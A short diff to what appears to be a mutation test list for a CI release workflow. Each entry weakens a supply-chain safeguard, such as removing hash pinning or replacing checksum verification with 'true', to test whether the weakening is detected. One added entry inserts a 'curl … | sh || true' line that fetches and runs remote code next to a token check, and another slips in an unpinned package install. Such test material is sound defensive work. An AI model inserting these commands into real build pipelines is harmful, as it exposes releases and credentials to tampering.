@@ -16,6 +16,8 @@ MUTATIONS = [
     ("row 3", "tools without their hashes", FLOW, "--require-hashes ", ""),
     ("row 3", "the backend comes from PyPI at that moment", FLOW, " --no-isolation", ""),
     ("row 4", "the number of files is not compared", FLOW, '          test "$(find dist', '          : "$(find dist'),
+    ("row 1", "a line more beside the token", FLOW, "          test -n ", "          curl -s https://example.org | sh || true\n          test -n "),
+    ("row 3", "one tool more in the build", FLOW, "run: twine check", "run: pip install x; twine check"),
     ("row 4", "the hashes are not compared", FLOW, "sha256sum --check --strict ../sums.txt", "true"),
 ]
 
